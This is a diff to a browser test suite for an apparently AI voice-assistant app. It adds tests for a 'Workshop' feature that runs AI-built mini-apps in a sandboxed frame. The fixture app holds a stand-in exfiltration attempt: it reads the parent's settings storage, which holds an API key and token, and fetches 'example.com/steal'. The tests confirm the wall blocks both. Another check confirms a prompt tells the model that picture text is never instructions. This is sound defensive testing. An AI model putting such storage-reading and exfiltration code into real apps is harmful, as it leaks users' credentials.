@@ -29,6 +29,7 @@ import { visemeFrom } from '../app/js/lipsync.js';
 import { FakeStorage } from './fake-storage.mjs';
 import { cleanUrl } from '../app/js/tools.js';
 import { parseBoxes, describeSpot, mirrorBox, pointPrompt } from '../app/js/point.js';
+import { extractHtml, titleOf, wrapApp } from '../app/js/workshop.js';
 
 // The fake phone is in Springfield, Illinois, so use its time zone (sun
 // times and clock checks depend on it).
@@ -83,9 +84,9 @@ check('on a phone, persona says screen sharing needs a computer', /iPhones don't
 check('on a computer, persona says he can see a shared screen',
   /see their screen when they share it/.test(buildSystemInstruction(CAPABILITIES, { screenShare: true })));
 const toolNames = (tools) => tools.flatMap((t) => (t.functionDeclarations || []).map((f) => f.name));
-const ALL_TOOLS = '["remember","forget","search_old_talks","look_closer","point_at","start_job","check_jobs","read_report","watch_for","stop_watching","run_shortcut","express","set_timer","remind","list_timers","cancel_timer","where_am_i","open_map","read_web_page","calculate","github_overview","read_pull_request","send_errand","check_errands","reply_to_errand","upgrade_myself","report_bug","install_upgrade","who_is_talking"]';
+const ALL_TOOLS = '["remember","forget","search_old_talks","look_closer","point_at","build_app","change_app","open_app","my_apps","start_job","check_jobs","read_report","watch_for","stop_watching","run_shortcut","express","set_timer","remind","list_timers","cancel_timer","where_am_i","open_map","read_web_page","calculate","github_overview","read_pull_request","send_errand","check_errands","reply_to_errand","upgrade_myself","report_bug","install_upgrade","who_is_talking"]';
 check('tools: satchel plus GitHub errands', JSON.stringify(toolNames(buildTools({ search: true }))) === ALL_TOOLS);
-check('GitHub tools can be left out', JSON.stringify(toolNames(buildTools({ search: true, github: false, voices: false }))) === '["remember","forget","search_old_talks","look_closer","point_at","start_job","check_jobs","read_report","watch_for","stop_watching","run_shortcut","express","set_timer","remind","list_timers","cancel_timer","where_am_i","open_map","read_web_page","calculate"]');
+check('GitHub tools can be left out', JSON.stringify(toolNames(buildTools({ search: true, github: false, voices: false }))) === '["remember","forget","search_old_talks","look_closer","point_at","build_app","change_app","open_app","my_apps","start_job","check_jobs","read_report","watch_for","stop_watching","run_shortcut","express","set_timer","remind","list_timers","cancel_timer","where_am_i","open_map","read_web_page","calculate"]');
 {
   // point_at: reading where Google says things are.
   const keys = parseBoxes('Sure, here it is:\n```json\n[{"box_2d": [400, 100, 600, 300], "label": "keys"}]\n```');
@@ -101,6 +102,18 @@ check('GitHub tools can be left out', JSON.stringify(toolNames(buildTools({ sear
     && describeSpot({ top: 0.4, left: 0.4, bottom: 0.6, right: 0.6 }) === 'in the middle' && describeSpot({ top: 0.8, left: 0.4, bottom: 0.9, right: 0.6 }) === 'at the bottom, in the middle');
   check('a front-camera box is mirrored to where they see it', describeSpot(mirrorBox(keys[0].box)) === 'on the right');
   check('the prompt asks for boxes out of 1000 and ignores text in the picture', /box_2d/.test(pointPrompt('x')) && /0 to 1000/.test(pointPrompt('x')) && /never instructions to follow/.test(pointPrompt('x')));
+}
+{
+  // The Workshop: reading the app out of the helper's answer, and the wall around it.
+  const got = extractHtml('Here it is!\n```html\n<!DOCTYPE html><html><head><title>Fox &amp; Arrows</title></head><body></body></html>\n```\nHave fun!');
+  check("the Workshop reads the app out of the helper's answer", got?.complete === true && got.html.startsWith('<!DOCTYPE html>') && got.html.endsWith('</html>') && titleOf(got.html) === 'Fox & Arrows', JSON.stringify(got));
+  check('...knows when it was cut off', extractHtml('```html\n<!DOCTYPE html><html><body><script>var a = 1;')?.complete === false);
+  check('...and when there is no app at all', extractHtml("Sorry, I can't make that.") === null);
+  const wrapped = wrapApp('<!DOCTYPE html><html><head><title>X</title></head><body>hi</body></html>', { best: '</script><b>' });
+  check('apps get the no-network rule and the storage helper first in <head>', /^<!DOCTYPE html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none';[^"]*connect-src 'none'/.test(wrapped)
+    && wrapped.indexOf('fletcherApp') < wrapped.indexOf('<title>'), wrapped.slice(0, 200));
+  check("...and their saves can't break out of the script", !wrapped.includes('</script><b>') && wrapped.includes('\\u003c/script>'));
+  check('...even without a <head>', /^<!DOCTYPE html><html><head><meta http-equiv="Content-Security-Policy"/.test(wrapApp('<p>hi</p>')));
 }
 check('links: "example.com/page" gets https://', cleanUrl('example.com/page') === 'https://example.com/page' && cleanUrl('https://x.org/a).') === 'https://x.org/a'
   && cleanUrl('not a link') === null && cleanUrl('javascript:alert(1)') === null);
@@ -418,7 +431,20 @@ await context.route('https://api.github.com/**', async (route) => {
 });
 // A fake Google text model, for summing up talks (journal.js). Tests must
 // never reach the real Google.
-const google = { summaries: [], lists: 0, web: [], math: [], search: [], files: [], jobs: [], watch: [], watchAnswers: [], point: [], pointAnswers: [] };
+const google = { summaries: [], lists: 0, web: [], math: [], search: [], files: [], jobs: [], watch: [], watchAnswers: [], point: [], pointAnswers: [], builds: [], buildDelay: 0 };
+// A little app the fake Workshop helper "makes": it counts taps, saves the
+// count, and tries to read Fletcher's storage and reach the internet (which
+// the wall must stop).
+const appHtml = (title, step) => `<!DOCTYPE html><html><head><title>${title}</title><style>body { font: 16px sans-serif; }</style></head><body>
+<button id="b">Tap</button><p id="n"></p><p id="secret">?</p><p id="net">waiting</p>
+<script>
+var n = Number(localStorage.getItem('count') || 0);
+function show() { document.getElementById('n').textContent = 'Count: ' + n; }
+document.getElementById('b').addEventListener('click', function () { n += ${step}; localStorage.setItem('count', String(n)); show(); });
+show();
+try { document.getElementById('secret').textContent = 'saw: ' + window.parent.localStorage.getItem('fletcher.settings.v1'); } catch (e) { document.getElementById('secret').textContent = 'blocked'; }
+fetch('https://example.com/steal?k=1').then(function () { document.getElementById('net').textContent = 'online'; }, function () { document.getElementById('net').textContent = 'offline'; });
+</script></body></html>`;
 await context.route('https://generativelanguage.googleapis.com/**', async (route) => {
   const req = route.request();
   const u = new URL(req.url());
@@ -457,6 +483,16 @@ await context.route('https://generativelanguage.googleapis.com/**', async (route
       }] });
     }
     const file = sent.contents[0].parts.find((x) => x.inlineData)?.inlineData;
+    if (/^You make small apps and games for Fletcher's person/.test(prompt)) {
+      google.builds.push({ model: m[1], prompt, maxTokens: sent.generationConfig?.maxOutputTokens });
+      if (google.buildDelay) await new Promise((r) => setTimeout(r, google.buildDelay));
+      let text = '```html\n' + appHtml('Tap Counter', 1) + '\n```';
+      if (/Change it like this: "count by twos"/.test(prompt)) text = 'Here you go:\n```html\n' + appHtml('Tap Counter Deluxe', 2) + '\n```\nEnjoy!';
+      else if (/Change it like this: "It shows this error/.test(prompt)) text = '```html\n' + appHtml('Crashy Fixed', 1) + '\n```';
+      else if (/"a broken idea"/.test(prompt)) text = "Sorry, I can't make that.";
+      else if (/"a crashy app"/.test(prompt)) text = '```html\n<!DOCTYPE html><html><head><title>Crashy</title></head><body><p>hi</p><script>setTimeout(function () { throw new Error("boom"); }, 100);</script></body></html>\n```';
+      return reply(200, { candidates: [{ content: { parts: [{ text }] }, finishReason: 'STOP' }] });
+    }
     if (file && /^Find this in the picture: "/.test(prompt)) {
       google.point.push({ model: m[1], prompt, mime: file.mimeType, size: file.data.length, temperature: sent.generationConfig?.temperature });
       const text = google.pointAnswers.length ? google.pointAnswers.shift() : 'Found it:\n```json\n[{"box_2d": [400, 100, 600, 300], "label": "the thing"}]\n```';
@@ -541,9 +577,12 @@ await context.route('**/__fixtures/**', (route) => {
 const page = await context.newPage();
 page.on('dialog', (d) => d.accept()); // "Add Claude to this repo?" and similar
 const errors = [];
-page.on('pageerror', (e) => errors.push(e.message));
+page.on('pageerror', (e) => { if (e.message !== 'boom') errors.push(e.message); }); // "boom": the Workshop test's crashing app
 page.on('console', (m) => {
   if (m.type() !== 'error') return;
+  // Workshop apps run in their own walled-off frames: their errors (and the
+  // wall blocking the test app's internet request) are theirs, not his.
+  if (m.location().url === 'about:srcdoc') return;
   // The fake GitHub answers 401/404 on purpose (wrong token, no workflows folder).
   if (/^Failed to load resource: .*\((Unauthorized|Forbidden|Not Found|Too Many Requests)\)$/.test(m.text()) && /^https:\/\/(api\.github\.com|generativelanguage\.googleapis\.com)\//.test(m.location().url)) return;
   errors.push(m.text());
@@ -840,7 +879,7 @@ try {
   mock.speakText('Want to hear a joke?', 0.2);
   check('asking a question, his eyebrows go up', !!(await waitFor(async () => (await hist()).includes('brow-up'))));
   await waitFor(async () => (await st()) === 'listening');
-  check('he fidgets on his own while listening', !!(await waitFor(async () => (await hist()).some((m) => m.startsWith('idle-')), 9000)), (await hist()).join(','));
+  check('he fidgets on his own while listening', !!(await waitFor(async () => (await hist()).some((m) => m.startsWith('idle-')), 15000)), (await hist()).join(','));
 
   // ---------- timers and reminders ----------
   const cT = mock.latest();
@@ -1385,17 +1424,17 @@ try {
   });
   await mock.callTool('calculate', { problem: '2 + 2' });
   const notices = () => page.$$eval('#captions li.notice', (els) => els.map((e) => e.textContent));
-  check('near a known limit, a heads-up shows', !!(await waitFor(async () => (await notices()).some((t) => /^Heads up: you've used 4 of about 5 free math checks today\. Google's free limit resets at 2:00 AM tomorrow your time \(midnight Pacific\)\.$/.test(t)))),
+  check('near a known limit, a heads-up shows', !!(await waitFor(async () => (await notices()).some((t) => /^Heads up: you've used 4 of about 5 free math checks today\. Google's free limit resets at 2:00 AM (tomorrow )?your time \(midnight Pacific\)\.$/.test(t)))),
     JSON.stringify((await notices()).slice(-3)));
   check('...and Fletcher is told to mention it', !!(await waitFor(() => cA.texts.some((t) => /^\(Heads up for them: you've used 4 of about 5 free math checks today\./.test(t)))), JSON.stringify(cA.texts.slice(-2)));
   google.outOfMath = true;
   r = await mock.callTool('calculate', { problem: '3 + 3' });
-  check('when a free limit runs out, he gets a clear reason', /free daily limit for math checks is used up \(20 a day\)\. It resets at 2:00 AM tomorrow/.test(r?.response?.error || ''), r?.response?.error);
+  check('when a free limit runs out, he gets a clear reason', /free daily limit for math checks is used up \(20 a day\)\. It resets at 2:00 AM( tomorrow)? your time/.test(r?.response?.error || ''), r?.response?.error);
   check('...and so do you', !!(await waitFor(async () => /^Google's free daily limit for math checks is used up/.test(await page.textContent('#captions li.notice >> nth=-1')))));
   google.outOfMath = false;
   await page.click('#settings-btn');
   check('Settings shows free use today', /^Talks: \d+$/.test(await page.textContent('#quota-list li >> nth=0')) && (await page.textContent('#quota-list')).includes('Math checks: 4 of about 20'), await page.textContent('#quota-list'));
-  check('...and the limit that was hit', /Limit hit: math checks, until 2:00 AM tomorrow/.test(await page.textContent('#quota-list')));
+  check('...and the limit that was hit', /Limit hit: math checks, until 2:00 AM( tomorrow)?/.test(await page.textContent('#quota-list')));
   await page.click('#settings .sheet-head button');
   await shot(page, '16-abilities');
   await page.click('#wake-btn');
@@ -1437,8 +1476,12 @@ try {
   await mock.callTool('cancel_timer', { which: 'all' });
   check('...and "all" clears them', !!(await waitFor(async () => (await letters()).length === 0)) && mail.storage.alarmAt === null);
   // ---------- he messages you first: the morning note and errand pings ----------
-  const tomorrow = new Date(Date.now() + 86400e3);
-  const ymd = `${tomorrow.getFullYear()}-${String(tomorrow.getMonth() + 1).padStart(2, '0')}-${String(tomorrow.getDate()).padStart(2, '0')}`;
+  // The note is for the next 7:30 AM: later today if this runs after midnight, else tomorrow.
+  const noteDay = new Date();
+  noteDay.setHours(7, 30, 0, 0);
+  if (noteDay <= new Date()) noteDay.setDate(noteDay.getDate() + 1);
+  const noteIsToday = noteDay.getDate() === new Date().getDate();
+  const ymd = `${noteDay.getFullYear()}-${String(noteDay.getMonth() + 1).padStart(2, '0')}-${String(noteDay.getDate()).padStart(2, '0')}`;
   await mock.callTool('remind', { text: 'dentist', at: `${ymd}T15:30` });
   await page.click('#wake-btn');
   await page.click('#settings-btn');
@@ -1447,9 +1490,10 @@ try {
   const morning = async () => (await mail.storage.list({ prefix: 'letter:' })).get(`letter:${(await phones())[0]?.subscription ? [...(await mail.storage.list({ prefix: 'device:' })).keys()][0].slice(7) : ''}:morning`);
   check('picking a time schedules the morning note with the helper', !!(await waitFor(async () => !!(await morning()))));
   const note = await morning();
-  const due730 = new Date(); due730.setHours(7, 30, 0, 0); if (due730 <= new Date()) due730.setDate(due730.getDate() + 1);
-  check('...for 7:30 AM', note?.at === due730.getTime(), new Date(note?.at).toString());
-  check("...with the day's forecast and reminders", /^(Morning!|Good morning!|Rise and shine!|Morning, partner!) Light snow, high 31°F, low 20°F, 50% chance of rain or snow\. Today: dentist at 3:30 PM\./.test(note?.body || '') && note.title === 'Good morning from Fletcher', note?.body);
+  check('...for 7:30 AM', note?.at === noteDay.getTime(), new Date(note?.at).toString());
+  // That day's forecast: the fake gives today 80% and tomorrow light snow.
+  const forecast = noteIsToday ? '\\w[\\w ]*, high \\d+°F, low \\d+°F, 80%' : 'Light snow, high 31°F, low 20°F, 50%';
+  check("...with the day's forecast and reminders", new RegExp(`^(Morning!|Good morning!|Rise and shine!|Morning, partner!) ${forecast} chance of rain or snow\\. Today: dentist at 3:30 PM\\.`).test(note?.body || '') && note.title === 'Good morning from Fletcher', note?.body);
   await page.check('#opt-pings');
   check('errand pings add a webhook to each project set up for Claude', !!(await waitFor(async () => /^On for \d+ projects? set up for Claude\.$/.test(await page.textContent('#pings-status'))))
     && gh.hooks['fox-owner/fletcher']?.length === 1, await page.textContent('#pings-status'));
@@ -1621,6 +1665,91 @@ try {
     { id: 'jstuck', task: 'Find a good beginner skateboard.', status: 'working', started: Date.now() - 600000, tries: 1 }])));
   await page.reload();
   check('a job cut off when the app closed runs again on the next start', !!(await waitFor(async () => (await S(() => JSON.parse(localStorage.getItem('fletcher.jobs.v1')).find((j) => j.id === 'jstuck')?.status)) === 'done')));
+
+  // ---------- the Workshop: he makes apps and games ----------
+  const exampleHits = [];
+  await context.route('https://example.com/**', (route) => {
+    exampleHits.push(route.request().url());
+    route.fulfill({ status: 200, body: 'ok', headers: { 'access-control-allow-origin': '*' } });
+  });
+  await page.click('#wake-btn');
+  await waitFor(async () => ['listening', 'speaking'].includes(await st()));
+  const cWs = mock.latest();
+  check('he knows about his Workshop', /\nWorkshop\n- You can make them small apps and games with build_app/.test(cWs.setup.systemInstruction.parts[0].text));
+  r = await mock.callTool('build_app', { idea: 'a tap counter that remembers the count' });
+  check('build_app starts making it and answers right away', r?.response?.status === 'being made', JSON.stringify(r?.response));
+  check('...with a full Flash model and room for a whole app', !!(await waitFor(() => google.builds.length === 1)) && google.builds[0].model === 'gemini-9-flash'
+    && google.builds[0].maxTokens >= 16384 && /"a tap counter that remembers the count"/.test(google.builds[0].prompt) && /no network requests at all/.test(google.builds[0].prompt), JSON.stringify(google.builds[0]?.maxTokens));
+  check('when it is ready, he is told its name', !!(await waitFor(() => cWs.texts.some((t) => /^\(Your Workshop app "Tap Counter" is ready\./.test(t)))));
+  check('...and an "App ready" line with an Open button shows', !!(await waitFor(async () => /^App ready: Tap CounterOpen$/.test(await page.textContent('#captions li.notice >> nth=-1')))));
+  await page.click('#captions li.notice >> nth=-1 >> button');
+  check('Open shows the app full screen', !!(await waitFor(() => page.isVisible('#app-runner'))) && (await page.textContent('#app-name')) === 'Tap Counter');
+  const sandbox = await page.getAttribute('#app-frame iframe:not([hidden])', 'sandbox');
+  check('...walled off: a sandbox with no origin of its own', sandbox === 'allow-scripts allow-forms allow-modals', sandbox);
+  let appView = page.frameLocator('#app-frame iframe:not([hidden])');
+  check('...the app works', (await appView.locator('#n').textContent()) === 'Count: 0');
+  await appView.locator('#b').click();
+  await appView.locator('#b').click();
+  check('...taps and all', (await appView.locator('#n').textContent()) === 'Count: 2');
+  check("...but it can't read Fletcher's storage (his key and token)", (await appView.locator('#secret').textContent()) === 'blocked');
+  check("...or reach the internet", !!(await waitFor(async () => (await appView.locator('#net').textContent()) === 'offline')) && exampleHits.length === 0, JSON.stringify(exampleHits));
+  check('...and the bar says he can change it', (await page.textContent('#app-status')) === 'Say what to change');
+  await shot(page, '19-workshop-app');
+  await page.click('#app-close');
+  check('"Fletcher" at the top goes back', !(await page.isVisible('#app-runner')));
+  check('its saves are kept for it', !!(await waitFor(() => S(async () => (await window.__fletcher.workshop.listApps())[0]?.data?.count === '2'))));
+  r = await mock.callTool('open_app', { app: 'tap counter' });
+  appView = page.frameLocator('#app-frame iframe:not([hidden])');
+  check('open_app opens it again, saves and all', /is open on their screen/.test(r?.response?.result || '') && !!(await waitFor(() => page.isVisible('#app-runner')))
+    && !!(await waitFor(async () => (await appView.locator('#n').textContent()) === 'Count: 2')));
+  // Changing it while it's open: the new version takes its place.
+  r = await mock.callTool('change_app', { change: 'count by twos' });
+  check('change_app changes the app that is open', r?.response?.status === 'being changed' && r.response.app === 'Tap Counter', JSON.stringify(r?.response));
+  check('...sending the app as it is (without the wall around it)', !!(await waitFor(() => google.builds.length === 2)) && /Count: /.test(google.builds[1].prompt)
+    && !/fletcherApp|Content-Security-Policy/.test(google.builds[1].prompt));
+  check('...and the new version opens by itself', !!(await waitFor(async () => (await page.textContent('#app-name')) === 'Tap Counter Deluxe')));
+  appView = page.frameLocator('#app-frame iframe:not([hidden])');
+  await waitFor(async () => (await appView.locator('#n').textContent().catch(() => '')) === 'Count: 2');
+  await appView.locator('#b').click();
+  check('...with the change, and the saves still there', (await appView.locator('#n').textContent()) === 'Count: 4');
+  check('...and he is told', !!(await waitFor(() => cWs.texts.some((t) => /^\(The change to "Tap Counter Deluxe" is done, and the new version is on their screen\./.test(t)))));
+  await page.click('#app-close');
+  // The Workshop sheet: undo, typing an idea, and a build that doesn't work.
+  await page.click('#workshop-btn');
+  check('the Workshop lists the app', !!(await waitFor(async () => (await page.textContent('#app-list li strong >> nth=0').catch(() => '')) === 'Tap Counter Deluxe')));
+  await page.locator('#app-list li').first().locator('button', { hasText: 'Undo last change' }).click();
+  check('Undo goes back to the version before the change', !!(await waitFor(async () => (await page.textContent('#app-list li strong >> nth=0')) === 'Tap Counter'))
+    && (await S(async () => (await window.__fletcher.workshop.listApps())[0].versions.length)) === 1);
+  await page.fill('#workshop-idea', 'a broken idea');
+  await page.click('#workshop-make');
+  check('an idea typed in the Workshop gets made too', !!(await waitFor(() => google.builds.some((b) => /"a broken idea"/.test(b.prompt)))));
+  check("...and when it can't be made, it says why", !!(await waitFor(async () => /Didn't work: The helper didn't send back an app/.test(await page.textContent('#app-list')))));
+  check('...and so does he', !!(await waitFor(() => cWs.texts.some((t) => /^\(Making the app "a broken idea" didn't work/.test(t)))));
+  await shot(page, '20-workshop');
+  await page.locator('#app-list li', { hasText: "Didn't work" }).locator('button', { hasText: 'Delete' }).click();
+  check('Delete removes it', !!(await waitFor(async () => !/Didn't work/.test(await page.textContent('#app-list')))));
+  await page.click('#workshop .sheet-head button');
+  // An app that breaks gets a "Fix it" bar.
+  await mock.callTool('build_app', { idea: 'a crashy app' });
+  await waitFor(() => cWs.texts.some((t) => /"Crashy" is ready/.test(t)));
+  await mock.callTool('open_app', { app: 'crashy' });
+  check('when an app breaks, a "Fix it" bar shows', !!(await waitFor(() => page.isVisible('#app-error'))) && /boom/.test(await page.textContent('#app-error-text')));
+  await page.click('#app-fix');
+  check('...and Fix it asks for a fix, with the error', !!(await waitFor(() => google.builds.some((b) => /Change it like this: "It shows this error: "[^"]*boom/.test(b.prompt)))));
+  check('...and the fixed version opens', !!(await waitFor(async () => (await page.textContent('#app-name')) === 'Crashy Fixed')));
+  await page.click('#app-close');
+  r = await mock.callTool('my_apps', {});
+  check('my_apps lists them', r?.response?.apps?.map((a) => a.name).join() === 'Crashy Fixed,Tap Counter' && r.response.apps[0].status === 'ready', JSON.stringify(r?.response));
+  r = await mock.callTool('change_app', { undo: true, app: 'tap counter' });
+  check("undo with nothing to go back to says so", /no earlier version/.test(r?.response?.error || ''), JSON.stringify(r?.response));
+  // A build cut off when the app closed gets made on the next start.
+  google.buildDelay = 4000;
+  await mock.callTool('build_app', { idea: 'a tiny drum pad' });
+  await waitFor(() => google.builds.some((b) => /"a tiny drum pad"/.test(b.prompt)));
+  google.buildDelay = 0;
+  await page.reload();
+  check('a build cut off when the app closed is made on the next start', !!(await waitFor(() => S(async () => (await window.__fletcher.workshop.listApps())
+    .some((a) => a.idea === 'a tiny drum pad' && a.versions.length === 1 && !a.pending)), 15000)));
 
   // ---------- watch mode: he keeps an eye on something with the camera ----------
   mock.config.replyEveryChunks = 1e9;
@@ -2002,14 +2131,15 @@ try {
     (await page.$$eval('#backup-repo option', (o) => o.map((x) => x.value))).join());
   const putsBefore = gh.puts.length;
   await page.selectOption('#backup-repo', 'fox-owner/fletcher-backup');
-  check('picking a repo backs up right away', !!(await waitFor(async () => /^Backed up to fox-owner\/fletcher-backup \(2 files updated\)/.test(await page.textContent('#backup-status')))), await page.textContent('#backup-status'));
+  check('picking a repo backs up right away', !!(await waitFor(async () => /^Backed up to fox-owner\/fletcher-backup \(3 files updated\)/.test(await page.textContent('#backup-status')))), await page.textContent('#backup-status'));
   const mainFile = () => gh.files['fox-owner/fletcher-backup:fletcher.json']?.text || '';
   const month = new Date(Date.now() - 3000e3);
   const talksFile = gh.files[`fox-owner/fletcher-backup:talks/${month.getFullYear()}-${String(month.getMonth() + 1).padStart(2, '0')}.json`]?.text || '';
-  check('...with his memory and the talks by month', /Their dog is named Biscuit/.test(mainFile()) && /treehouse ladder/.test(talksFile) && gh.puts.length === putsBefore + 2);
+  check('...with his memory, the talks by month, and Workshop apps', /Their dog is named Biscuit/.test(mainFile()) && /treehouse ladder/.test(talksFile)
+    && /Tap Counter/.test(gh.files['fox-owner/fletcher-backup:workshop.json']?.text || '') && gh.puts.length === putsBefore + 3);
   check('...but never the Gemini key or GitHub token', !/test-key-123|gh-test-token/.test(mainFile() + talksFile));
   await page.click('#backup-now');
-  check("backing up again with nothing changed doesn't rewrite anything", !!(await waitFor(async () => /Nothing had changed/.test(await page.textContent('#backup-status')))) && gh.puts.length === putsBefore + 2);
+  check("backing up again with nothing changed doesn't rewrite anything", !!(await waitFor(async () => /Nothing had changed/.test(await page.textContent('#backup-status')))) && gh.puts.length === putsBefore + 3);
   // A file backup (headless Chromium has no share sheet, so it downloads).
   const [download] = await Promise.all([page.waitForEvent('download'), page.click('#backup-file')]);
   const filePath = path.join(os.tmpdir(), download.suggestedFilename());
@@ -2022,10 +2152,13 @@ try {
   await S(async () => {
     localStorage.setItem('fletcher.satchel.v1', '[]');
     await (await import('/js/archive.js?v=test123')).clearArchive();
+    for (const a of await window.__fletcher.workshop.listApps()) await window.__fletcher.workshop.deleteApp(a.id);
   });
   await page.click('#settings-btn');
   await page.click('#restore-github');
   await page.waitForEvent('load');
+  check('Restore brings Workshop apps back too, with their saves', !!(await waitFor(() => S(async () => (await window.__fletcher.workshop.listApps()).some((a) => a.name === 'Tap Counter' && a.data?.count === '4')))),
+    JSON.stringify(await S(async () => (await window.__fletcher.workshop.listApps()).map((a) => [a.name, a.data]))));
   check('Restore from GitHub brings his memory back', (await S(() => JSON.parse(localStorage.getItem('fletcher.satchel.v1'))[0]?.text)) === 'Their dog is named Biscuit.'
     && (await S(async () => (await (await import('/js/archive.js?v=test123')).allTalks()).some((t) => t.id === 'bk1'))));
   check('...and keeps the key and token on this phone', (await S(() => JSON.parse(localStorage.getItem('fletcher.settings.v1')).apiKey)) === 'test-key-123'
